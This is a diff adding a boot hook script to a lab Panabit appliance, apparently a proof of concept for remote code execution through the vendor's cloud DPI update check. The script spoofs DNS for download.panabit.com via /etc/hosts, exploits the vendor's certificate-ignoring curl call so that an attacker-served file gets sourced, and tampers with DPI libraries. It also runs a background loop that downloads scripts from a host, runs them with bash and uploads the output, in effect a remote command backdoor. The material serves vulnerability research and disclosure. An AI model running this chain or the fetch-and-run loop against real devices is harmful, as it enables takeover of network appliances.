@@ -1,0 +1,100 @@
+#!/bin/sh
+# B08-25 lab hook inside the installed Panabit guest (etc/rc.d/rc3.d/S99zzpoc, runs after
+# rc.local -> "ipectrl start").  It OBSERVES, plants the attacker's DNS answer (/etc/hosts) and
+# calls the UNMODIFIED vendor scripts.  Evidence goes to /dev/ttyS2 -> host file ttyS2.log.
+export PATH=/sbin:/bin:/usr/sbin:/usr/bin
+port=/dev/ttyS2
+up() { cut -d' ' -f1 /proc/uptime; }
+say() { echo "[lab uptime=$(up)] $*"; }
+md5s() { md5sum /usr/ramdisk/bin/dpi.so /usr/ramdisk/bin/dict.so /usr/panabit/bin/dpi.so /usr/panabit/bin/dict.so 2>&1; }
+MARK=/tmp/poc_cloud_info_rce.txt
+SNC=/usr/ramdisk/app/webui/bin/system_news_check
+CURL=/usr/bin/curl
+URL=https://download.panabit.com:9443/api/DPI_TANG.info
+
+(
+say '--- LAB START ---'
+date; uname -a; echo "cmdline: $(cat /proc/cmdline)"; id
+[ -f /etc/PG.conf ] && . /etc/PG.conf
+echo "PG.conf: RAMDISK=${RAMDISK} PGPATH=${PGPATH} PGETC=${PGETC} DATAPATH=${DATAPATH} ADMIN_PORT=${ADMIN_PORT}"
+i=0
+while [ $i -lt 180 ]; do
+  if [ -x ${SNC} ] && /usr/ramdisk/bin/floweye config stat 2>/dev/null | grep -q '^cfgload=1'; then break; fi
+  sleep 1; i=$((i+1))
+done
+say "vendor system ready after ${i}s ($(/usr/ramdisk/bin/floweye config stat 2>&1 | grep '^cfgload='))"
+sleep 3
+
+# lab command channel: host drops scripts into runs/<run>/queue, output returns in runs/<run>/reports
+mkdir -p /tmp/labcmd
+(
+  n=0
+  while true; do
+    if ${CURL} -s -m 5 http://192.168.0.1:8000/cmd -o /tmp/labcmd/cmd.sh && [ -s /tmp/labcmd/cmd.sh ] \
+       && ! grep -q '^NO-CMD' /tmp/labcmd/cmd.sh; then
+      n=$((n+1))
+      { echo "=== lab command #$n at $(date '+%F %T') uptime=$(up) ==="; cat /tmp/labcmd/cmd.sh; echo '--- output ---'; } > /tmp/labcmd/out.txt
+      bash /tmp/labcmd/cmd.sh >> /tmp/labcmd/out.txt 2>&1; echo "exit=$?" >> /tmp/labcmd/out.txt
+      ${CURL} -s -m 60 --data-binary @/tmp/labcmd/out.txt http://192.168.0.1:8000/report -o /dev/null
+    fi
+    sleep 2
+  done
+) </dev/null >/dev/null 2>&1 &
+
+say '--- BASELINE (unmodified vendor system) ---'
+echo "[vendor script]"; ls -la ${SNC}; md5sum ${SNC}
+echo "[sha256]"; sha256sum ${SNC}
+echo "[cloud-check conf files]"; ls -la ${PGETC}/web/ 2>&1 | grep -i -E 'check|total'
+echo "[system_news_check processes]"; ps -eo pid,ppid,user,args | grep '[s]ystem_news_check' || echo "(none running)"
+echo "[other cloud clients]"; ps -eo pid,ppid,user,args | grep -E '[c]heck_apupgrade|[p]a_malc_sync|[c]url' || true
+echo "[hosts]"; grep -v '^#' /etc/hosts; grep '^hosts' /etc/nsswitch.conf; grep nameserver /etc/resolv.conf
+echo "[curl used by the vendor script]"; which curl; ${CURL} --version | head -1
+echo "[md5 before]"; md5s
+echo "[upgrade dir]"; ls -la /usr/ramdisk/upgrade 2>&1
+echo "[marker file]"; ls -la ${MARK} /usr/panabit/poc_cloud_info_rce_persistent.txt 2>&1
+
+say '--- ATTACKER DNS: download.panabit.com -> attacker server (lab: /etc/hosts entry) ---'
+echo "192.168.0.1 download.panabit.com" >> /etc/hosts
+echo "[resolve]"; getent hosts download.panabit.com
+
+say '--- CONTROL 1: vendor curl WITHOUT -k against the attacker server ---'
+${CURL} --connect-timeout 10 -m 20 -s -o /tmp/ctl_nok.out -w 'http=%{http_code}\n' ${URL}; echo "exit=$? (60 = SSL certificate problem)"
+${CURL} --connect-timeout 10 -m 20 -s -o /dev/null -w 'http=%{http_code}\n' ${URL} 2>&1 | tail -2
+sleep 1
+
+say '--- CONTROL 2: same URL with -k (exactly the vendor CURL flags, system_news_check:23) ---'
+${CURL} --connect-timeout 60 -m 120 -s -k -o /tmp/ctl_k.out -w 'http=%{http_code}\n' ${URL}; echo "exit=$?"
+echo "[body returned by the attacker server]"; cat /tmp/ctl_k.out
+sleep 1
+
+say '--- POC A: vendor entry point "system_news_check get_dpi_news" (= ajax_sys_news now_upgrade_check:114) ---'
+${SNC} get_dpi_news; echo "exit=$?"
+echo "[upgrade dir right after the call]"; ls -la /usr/ramdisk/upgrade/ 2>&1
+echo "[marker file written by the sourced cloud file]"; cat ${MARK} 2>&1
+echo "[persistent marker on the application partition]"; cat /usr/panabit/poc_cloud_info_rce_persistent.txt 2>&1
+echo "[system_dpi.info written by the vendor script]"; cat /usr/ramdisk/tmp/sys_new/system_dpi.info 2>&1
+echo "[cloud_dpi.info as fetched]"; cat /usr/ramdisk/tmp/sys_new/cloud_dpi.info 2>&1
+sleep 8
+echo "[after ipe_monitor handled 'upgrade_sigdb']"; ls -la /usr/ramdisk/upgrade/ 2>&1; cat /usr/ramdisk/tmp/dpiupresult 2>&1
+echo "[md5 after]"; md5s
+echo "[attacker marker inside /usr/panabit/bin/dict.so]"; strings /usr/panabit/bin/dict.so | grep -a 'B08-25' || echo "(marker not found)"
+say '--- END POC A ---'
+
+say '--- POC B: admin switches the online check on (ajax_sys_news set_dpi_conf:79-83): enable=1, upgrade=0, notice=0 ---'
+mkdir -p ${PGETC}/web
+printf 'enable=1\nupgrade=0\nnotice=0\n' > ${PGETC}/web/system_dpi_check.conf
+cat ${PGETC}/web/system_dpi_check.conf
+/usr/ramdisk/app/webui/appctrl start sys_new_check >/dev/null 2>&1 &
+sleep 3
+echo "[daemon]"; ps -eo pid,ppid,user,args | grep '[s]ystem_news_check' || echo "(not running)"
+cp ${MARK} ${MARK}.pocA; rm -f ${MARK}
+say 'waiting 160 s for the first cycle of the vendor daemon (system_news_check:332-358: first run 120 s after start)'
+sleep 160
+echo "[marker file: payload executed inside the vendor daemon]"; cat ${MARK} 2>&1 || echo "(no marker)"
+echo "[daemon still running]"; ps -eo pid,ppid,user,args | grep '[s]ystem_news_check' || echo "(not running)"
+echo "[system_dpi.info]"; cat /usr/ramdisk/tmp/sys_new/system_dpi.info 2>&1
+echo "[conf]"; cat ${PGETC}/web/system_dpi_check.conf
+echo "[md5 after B]"; md5s
+say '--- END POC B ---'
+) </dev/null >"$port" 2>&1 &
+exit 0
